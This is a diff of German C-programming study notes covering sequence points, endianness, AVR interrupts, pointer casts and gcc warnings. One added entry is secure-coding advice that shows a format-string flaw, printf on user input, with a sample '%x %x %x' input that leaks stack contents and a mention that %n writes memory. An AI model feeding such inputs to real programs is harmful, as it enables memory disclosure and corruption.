+name = "Seiteneffekte / Sequenzpunkte (i++ + ++i)"
+topic = "C"
+summary = "i++ + ++i, Reihenfolge der Argumente, Kurzschluss && ||, Zuweisung als Ausdruck, Makro mit i++"
+keywords = "seiteneffekt seiteneffekte sequenzpunkt sequence point undefiniert i++ ++i reihenfolge argumente auswertung kurzschluss zuweisung ausdruck makro"
+text = '''
+Seiteneffekt: ein Ausdruck ändert etwas (i++, x = 5, Ausgabe, Aufruf einer Funktion, die das tut).
+Sequenzpunkt: alle Seiteneffekte davor sind erledigt – am ; , nach dem linken Teil von && || ?:
+  und vom Komma-Operator, vor dem Aufruf einer Funktion (nach allen Argumenten).
+
+Undefiniert: dieselbe Variable zwischen zwei Sequenzpunkten zweimal ändern, oder ändern
+und für etwas anderes lesen:
+  i++ + ++i      i = i++;      a[i] = i++;      printf ("%d %d\n", i, i++);
+  gcc -Wall: "operation on 'i' may be undefined [-Wsequence-point]"
+  Was gcc 14 (x86-64) daraus macht – nur zur Erklärung, NICHT verlassen:
+    i = 1; i++ + ++i -> 4;   i = 1; printf ("%d %d\n", i, i++) -> "2 1"
+
+Reihenfolge der Argumente ist nicht festgelegt:  f (g (), h ())  – g oder h zuerst?
+  gcc 14 x86-64 ruft hier h vor g auf. Abhilfe: a = g (); b = h (); f (a, b);
+
+Kurzschluss: a && b – b nur, wenn a wahr;  a || b – b nur, wenn a falsch
+  if (p != NULL && p->wert > 0)   sicher, p wird erst geprüft
+  if (x > 0 && y++)               y++ passiert nur, wenn x > 0!
+
+Zuweisung ist ein Ausdruck (Wert = der zugewiesene Wert):
+  a = b = 0;     while ((c = getchar ()) != EOF)
+  if (x = 0) …   nie wahr, x danach 0 (gcc -Wall: "suggest parentheses around assignment")
+
+Makro mit Seiteneffekt:  #define QUADRAT(x) ((x) * (x))
+  QUADRAT (i++) -> ((i++) * (i++)): i zweimal erhöht, undefiniert (gcc 14, i = 3: 12, i danach 5)
+  QUADRAT (f ()) ruft f zweimal auf.   Abhilfe: static inline int quadrat (int x) { return x * x; }
+'''
+
+# ===== Hardware (Bits, Speicher, Mikrocontroller) =====
 
 [[entry]]
 name = "Endianness (Byte-Reihenfolge)"
-topic = "HP"
+topic = "Hardware"
 summary = "Little- und Big-Endian: in welcher Reihenfolge die Bytes einer Zahl im Speicher liegen"
 keywords = "endianness endian byte reihenfolge little big speicher mehrbyte msb lsb x86 netzwerk"
 text = '''
@@ -3476,34 +4459,35 @@ Feststellen:
   uint8_t *p = (uint8_t *) &x;
   printf ("%02x\n", p[0]);     /* 04: Little-Endian, 01: Big-Endian */
 Hexdump zeigt die Speicherreihenfolge: 0x12345678 auf x86 -> 78 56 34 12
-"Für welche Zahl steht a3 90?"  Kommt darauf an:
-  uint16_t LE 0x90a3 = 37027,  BE 0xa390 = 41872;  einzeln als int8_t a3 = -93
+"Für welche Zahl steht c8 4f?"  Kommt darauf an:
+  uint16_t LE 0x4fc8 = 20424,  BE 0xc84f = 51279;  einzeln als int8_t c8 = -56
 Netz: htons / htonl (Host -> Netz = Big-Endian), ntohs / ntohl zurück (arpa/inet.h)
-Zahl als Text ausgeben (Klausurmuster): siehe Zahlen als String ausgeben
+Zahlen als Text gelesen (printf %s auf ein Zahlenfeld): siehe Zahlen als String ausgeben
 '''
 
 [[entry]]
 name = "Zahlen als String ausgeben (%s)"
-topic = "HP"
-summary = "Klausurmuster printf (\"%s\", zahlen): Bytes als Text lesen, Endianness bestimmen"
+topic = "Hardware"
+summary = "Ein Zahlenfeld mit %s ausgeben: Bytes als Text lesen, daraus die Endianness bestimmen"
 keywords = "zahl als string ausgeben printf %s zahlen text hello world trick endianness ascii bytes"
 text = '''
-uint16_t numbers[] = { 25928, …, 0 };   printf ("%s\n", numbers);
+uint16_t feld[] = { 28493, 28265, 33 };   /* 33 = 0x0021: "!" und das 0-Byte */
+printf ("%s\n", feld);                   -> Moin!
 Warnung: %s erwartet char *, bekommt uint16_t * [-Wformat=] – läuft trotzdem.
 Lösung: jede Zahl in Hex, in Bytes zerlegen, Bytes als ASCII lesen:
-  25928 = 0x6548  -> Little-Endian im Speicher 48 65 = "He"  (Big-Endian: 65 48 = "eH")
+  28493 = 0x6f4d  -> Little-Endian im Speicher 4d 6f = "Mo"  (Big-Endian: 6f 4d = "oM")
   Ergibt der Text in LE-Reihenfolge Sinn, ist der Rechner Little-Endian.
-uint32_t statt uint16_t: 0x00006548 -> 48 65 00 00 -> "He", dann Schluss (0-Byte)
-uint8_t: 25928 passt nicht -> nur das untere Byte 0x48 bleibt [-Woverflow]
+uint32_t statt uint16_t: 0x00006f4d -> 4d 6f 00 00 -> "Mo", dann Schluss (0-Byte)
+uint8_t: 28493 passt nicht -> nur das untere Byte 0x4d bleibt [-Woverflow]
 struct mit Füll-Bytes dazwischen: siehe struct-Padding
-Umrechnen:  printf ("%x\n", 25928);   printf ("%c%c\n", 0x48, 0x65);
-  Shell: printf '%x\n' 25928    echo "obase=16; 25928" | bc    printf '\x48\x65\n'
+Umrechnen:  printf ("%x\n", 28493);   printf ("%c%c\n", 0x4d, 0x6f);
+  Shell: printf '%x\n' 28493    echo "obase=16; 28493" | bc    printf '\x4d\x6f\n'
 ASCII: 0x20 Leerz.  0x21 !  0x2c ,  0x30 '0'  0x41 'A'  0x61 'a'  0x0a '\n'  (man ascii)
 '''
 
 [[entry]]
 name = "struct-Padding / Alignment"
-topic = "HP"
+topic = "Hardware"
 summary = "Füll-Bytes in structs: sizeof, offsetof, Ausrichtung bei -m32 und -m64"
 keywords = "struct padding alignment ausrichtung füllbytes größe sizeof offsetof m32 m64 speicher layout"
 text = '''
@@ -3523,7 +4507,7 @@ gcc -m32 braucht gcc-multilib (apt).
 
 [[entry]]
 name = "-m32 / -m64 Typgrößen"
-topic = "HP"
+topic = "Hardware"
 summary = "sizeof von long, Zeigern und size_t in 32- und 64-Bit-Programmen"
 keywords = "m32 m64 32 bit 64 bit typgröße sizeof long zeiger pointer multilib i386 amd64 x86"
 text = '''
@@ -3538,13 +4522,13 @@ float / double   4 / 8         4 / 8
 long double      12            16
 uint64_t, double im struct ausgerichtet auf: 4 (-m32)   8 (-m64)
 printf: long %ld, long long %lld, size_t %zu,
-  uint64_t: printf ("%" PRIx64 "\n", x);  (#include <inttypes.h>; %lx nur bei -m64 richtig)
+  uint64_t: printf ("v = %" PRIu64 " = 0x%" PRIx64 "\n", v, v);   (inttypes.h; %lx nur bei -m64 richtig)
 gcc -m32 -Wall x.c     braucht gcc-multilib (apt)
 '''
 
 [[entry]]
 name = "Zweierkomplement"
-topic = "HP"
+topic = "Hardware"
 summary = "Negative Ganzzahlen: -x = ~x + 1, Wertebereiche, Überlauf"
 keywords = "zweierkomplement negative zahl binär vorzeichen invertieren überlauf wertebereich signed unsigned"
 text = '''
@@ -3563,7 +4547,7 @@ printf ("%d %u %x\n", -1, (unsigned) -1, (unsigned) -1);   -1 4294967295 fffffff
 
 [[entry]]
 name = "IEEE 754 float / double"
-topic = "HP"
+topic = "Hardware"
 summary = "Gleitkomma-Bits: Vorzeichen, Exponent mit Bias, Mantisse"
 keywords = "ieee 754 gleitkomma float double bits exponent mantisse bias vorzeichen kommazahl rundung"
 text = '''
@@ -3581,7 +4565,7 @@ Bits ansehen:  float f = 5.0f;  uint32_t u;  memcpy (&u, &f, 4);  printf ("%08x\
 
 [[entry]]
 name = "volatile"
-topic = "HP"
+topic = "Hardware"
 summary = "Variable bei jedem Zugriff im Speicher lesen: für ISR-Variablen und I/O-Ports"
 keywords = "volatile optimierung register speicher interrupt isr hardware port wegoptimieren"
 text = '''
@@ -3589,16 +4573,16 @@ volatile: der Compiler muss die Variable immer im Speicher (RAM) lesen und schre
 darf sie nicht in einem Prozessorregister zwischenspeichern ("nicht wegoptimieren").
 Nötig für
   - Variablen, die eine Interrupt-Routine ändert:
-      volatile uint8_t key_pressed = 0;
-      ISR (INT0_vect) { key_pressed = 1; }
-      while (!key_pressed) ;     /* ohne volatile mit -O evtl. Endlosschleife */
+      volatile uint8_t taste = 0;
+      ISR (INT0_vect) { taste = 1; }
+      while (!taste) ;           /* ohne volatile mit -O evtl. Endlosschleife */
   - I/O-Register: PORTD ist beim ATmega328P (*(volatile uint8_t *) ((0x0B) + 0x20))
 volatile macht nichts atomar und ersetzt keine Thread-Synchronisation.
 '''
 
 [[entry]]
 name = "Interrupt / ISR"
-topic = "HP"
+topic = "Hardware"
 summary = "Unterprogramm, das ein Gerät per Signal auslöst; Interrupt-Vektor, sei/cli"
 keywords = "interrupt isr unterbrechung vektor handler sei cli avr timer externes signal busy waiting"
 text = '''
@@ -3612,13 +4596,13 @@ AVR ATmega328P (avr-gcc -mmcu=atmega328p, #include <avr/interrupt.h>):
   EICRA = 1 << ISC00 | 1 << ISC01;   INT0 bei steigender Flanke
   EIMSK = 1 << INT0;                 INT0 einschalten
   sei ();                            Interrupts ein
-Gegenstück Busy Waiting (ständig abfragen):  while ((PINC & 0x02) == 0) ;
+Gegenstück Busy Waiting (ständig abfragen):  while (!(PINB & (1 << PB4))) ;   /* bis PB4 high */
 Mit dem Hauptprogramm geteilte Variablen: volatile. ISR kurz halten.
 '''
 
 [[entry]]
 name = "Portregister: Bits setzen (PORTB, DDRB, PINB)"
-topic = "HP"
+topic = "Hardware"
 summary = "Mikrocontroller-Ports: DDR = Richtung, PORT = Ausgabe bzw. Pull-up, PIN = Eingang"
 keywords = "port portregister bit setzen löschen ddr pin ausgang eingang led taster mikrocontroller avr"
 text = '''
@@ -3640,7 +4624,7 @@ Ohne Betriebssystem darf main nicht enden:  while (1) { … }
 
 [[entry]]
 name = "Pull-up / Pull-down"
-topic = "HP"
+topic = "Hardware"
 summary = "Widerstand gibt einem offenen Eingang (Taster) einen festen Pegel"
 keywords = "pull up pull down widerstand taster schalter eingang offen pegel undefiniert intern"
 text = '''
@@ -3654,7 +4638,7 @@ Interner Pull-Up (AVR): Pin als Eingang (DDR-Bit 0) und PORT-Bit 1:
 
 [[entry]]
 name = "Landau-Symbole O(n)"
-topic = "HP"
+topic = "Hardware"
 summary = "Ordnung eines Algorithmus: O(1), O(log n), O(n), O(n log n), O(n²), O(2^n)"
 keywords = "landau o notation komplexität laufzeit ordnung algorithmus schnell langsam aufwand"
 text = '''
@@ -3674,15 +4658,15 @@ Antwort mit Begründung: "O(n²), weil die innere Schleife für jedes i bis zu n
 
 [[entry]]
 name = "Rekursion (Fakultät, Hanoi)"
-topic = "HP"
+topic = "Hardware"
 summary = "Funktion ruft sich selbst auf: Abbruchbedingung, Fakultät, Türme von Hanoi"
 keywords = "rekursion rekursiv fakultät türme von hanoi selbst aufruf abbruch stack"
 text = '''
-int fak (int n)
+unsigned long fakultaet (unsigned int n)
 {
-  if (n <= 1)
-    return 1;               /* Abbruchbedingung */
-  return n * fak (n - 1);   /* int reicht bis 12! */
+  if (n < 2)                         /* Abbruch: 0! = 1! = 1 */
+    return 1;
+  return n * fakultaet (n - 1);      /* -m64: reicht bis 20!, -m32: bis 12! */
 }
 Türme von Hanoi: n Scheiben von start nach ziel
 void verschiebe (int n, int start, int ziel, int hilf)
@@ -3699,7 +4683,7 @@ Jeder Aufruf belegt Stack: Tiefe n -> Speicher O(n); zu tief -> Segmentation fau
 
 [[entry]]
 name = "PBM (P4 / P1)"
-topic = "HP"
+topic = "Hardware"
 summary = "Schwarzweiß-Bild: Kopf P4, Breite Höhe, Bits MSB first, Zeilen auf Bytes aufgefüllt"
 keywords = "pbm bild format schwarz weiß bitmap p4 p1 netpbm pixel msb grafik datei"
 text = '''
@@ -3712,12 +4696,12 @@ P1 (Text): "P1", Breite Höhe, dann je Pixel eine Ziffer 0 oder 1
 Beispiel 10 x 1, Pixel 0 und 9 schwarz:  50 34 0a 31 30 20 31 0a 80 40
   ("P4\n10 1\n", dann 2 Bytes; 6 Füllbits)
 Ansehen: hexdump -C bild.pbm;  display bild.pbm;  pbmtopgm, pnmtopng (apt: netpbm)
-Vorlage in C: Kürzel pbm (Tab) – pbm_open, pbm_line, pbm_close
+Vorlage in C: Kürzel pbm (Tab) – bild_schreiben (ganzes Bild aus Textzeilen)
 '''
 
 [[entry]]
 name = "XBM"
-topic = "HP"
+topic = "Hardware"
 summary = "Bild als C-Array: LSB first, Breite und Höhe als #define, per #include einbinden"
 keywords = "xbm bild c array lsb x bitmap include define bits grafik format"
 text = '''
@@ -3736,16 +4720,16 @@ convert bild.xbm bild.png (ImageMagick)
 
 [[entry]]
 name = "printf %02x / %c (Bytes)"
-topic = "HP"
+topic = "Hardware"
 summary = "Bytes als Hex mit führender Null, Zahl als Zeichen, Hex-Ziffern von Hand"
 keywords = "printf hex mit führender null %02x %c zeichen byte ascii hexziffer ausgeben ohne %x"
 text = '''
-printf ("%02x ", *p);         ein Byte als 2 Hex-Ziffern: 0a statt a
+printf ("%02x", b);           ein Byte als 2 Hex-Ziffern: 0a statt a
 printf ("%08x", u);           32 Bit, 8 Stellen;  %X Großbuchstaben, %#x mit 0x
 printf ("%c", 72);            Zahl als Zeichen: H;   printf ("%d", 'H')  -> 72
 Bytes eines Objekts ausgeben:
   unsigned char *p = (unsigned char *) &x;
-  for (size_t i = 0; i < sizeof x; i++) printf ("%02x ", p[i]);
+  for (size_t i = 0; i < sizeof x; i++) printf (" %02x", p[i]);
 Hex-Ziffer von Hand:
   ziffer < 10 ? '0' + ziffer : 'a' + ziffer - 10      Ziffern über x % 16 und x / 16
 Zurück: c >= 'a' ? c - 'a' + 10 : c - '0'
@@ -3754,24 +4738,70 @@ char kann vorzeichenbehaftet sein: (char) 0xe4 als %02x -> ffffffe4; unsigned ch
 
 [[entry]]
 name = "gcc-Warnungen verstehen"
-topic = "HP"
+topic = "Hardware"
 summary = "Häufige Meldungen von gcc -Wall erklären; was gcc 14 zum Fehler gemacht hat"
 keywords = "warnung warning gcc wall erklären compiler meldung format overflow pointer implicit unused fehler"
 text = '''
 format '%s' expects argument of type 'char *', but argument 2 has type 'uint16_t *' [-Wformat=]
   Format passt nicht zum Typ – printf liest die Bytes trotzdem
-unsigned conversion from 'int' to 'unsigned char' changes value from '25928' to '72' [-Woverflow]
-  Wert passt nicht in den Typ, nur das untere Byte bleibt (0x6548 -> 0x48)
+unsigned conversion from 'int' to 'unsigned char' changes value from '28493' to '77' [-Woverflow]
+  Wert passt nicht in den Typ, nur das untere Byte bleibt (0x6f4d -> 0x4d)
 statement with no effect [-Wunused-value]       z. B. x == 2; statt x = 2;
 too many arguments for format [-Wformat-extra-args]
 suggest parentheses around assignment used as truth value     if (x = n)
 'y' is used uninitialized [-Wuninitialized]
 comparison of integer expressions of different signedness   (nur mit -Wextra)
+operation on 'i' may be undefined [-Wsequence-point]   i++ + ++i – siehe Seiteneffekte
+cast from pointer to integer of different size [-Wpointer-to-int-cast]   nur -m64
+cast to pointer from integer of different size [-Wint-to-pointer-cast]   – siehe Zeiger und int casten
+format not a string literal and no format arguments [-Wformat-security]   printf (s);
+  (nur mit -Wformat-security) – siehe printf (s) ohne Format
 Seit gcc 14 FEHLER statt Warnung (Programm wird nicht gebaut):
   initialization of 'char *' from incompatible pointer type 'uint64_t *'
     -> mit Cast schreiben: char *s = (char *) &x;
   implicit declaration of function 'foo'  -> #include / Prototyp fehlt
   zur Not: gcc -fpermissive (wieder nur Warnungen)
+'''
+
+[[entry]]
+name = "Zeiger und int casten (-m32 / -m64)"
+topic = "Hardware"
+summary = "Adresse in int speichern: -m64 warnt (-Wpointer-to-int-cast, -Wint-to-pointer-cast) und stürzt ab, -m32 nicht"
+keywords = "zeiger int cast adresse speichern pointer to int integer pointer-to-int-cast int-to-pointer-cast m32 m64 absturz segmentation fault intptr_t uintptr_t"
+text = '''
+int *p = malloc (sizeof (int));
+*p = 42;
+int  a = (int) p;       /* Adresse in int */
+int *q = (int *) a;     /* und zurück */
+printf ("%d\n", *q);
+
+gcc -Wall -m64:
+  warning: cast from pointer to integer of different size [-Wpointer-to-int-cast]
+  warning: cast to pointer from integer of different size [-Wint-to-pointer-cast]
+  Lauf: Segmentation fault – Zeiger 8 Byte, int 4 Byte: die oberen 4 Bytes der Adresse
+  gehen verloren (Heap liegt bei 0x55…/0x7f…), q zeigt ins Leere
+gcc -Wall -m32: keine Warnung, Ausgabe 42 – Zeiger und int sind beide 4 Byte
+  (-m32 braucht apt: gcc-multilib)
+Ohne Cast (int a = p; int *q = a;): in gcc 14 ein FEHLER
+  "makes integer from pointer without a cast [-Wint-conversion]"
+Richtig: uintptr_t / intptr_t aus stdint.h – immer so groß wie ein Zeiger:
+  uintptr_t u = (uintptr_t) p;   int *q = (int *) u;     Adresse ausgeben: %p mit (void *) p
+Größen: siehe -m32 / -m64 Typgrößen
+'''
+
+[[entry]]
+name = "printf (s) ohne Format (-Wformat-security)"
+topic = "Hardware"
+summary = "Text als Format-String: %x/%n darin lesen oder schreiben den Stack; printf (\"%s\", s) statt printf (s)"
+keywords = "printf ohne format format string sicherheit format-security formatstring angriff benutzereingabe %n %x puts"
+text = '''
+printf (eingabe);         /* eingabe kommt vom Benutzer */
+  Eingabe "%x %x %x" -> printf holt drei Werte, die nie übergeben wurden: Stack-Inhalt
+  (z. B. "68a99ba8 68a99bc0 90e9ddd8"); %n schreibt sogar in den Speicher.
+gcc 14 warnt nur mit -Wformat-security (oder -Wformat=2), nicht mit -Wall -Wextra allein:
+  warning: format not a string literal and no format arguments [-Wformat-security]
+Richtig:  printf ("%s", eingabe);    puts (eingabe);  (mit \n)    fputs (eingabe, stdout);
+Gleiche Falle: fprintf (f, s), sprintf (buf, s), syslog (prio, s)
 '''
 
 # ===== Make =====
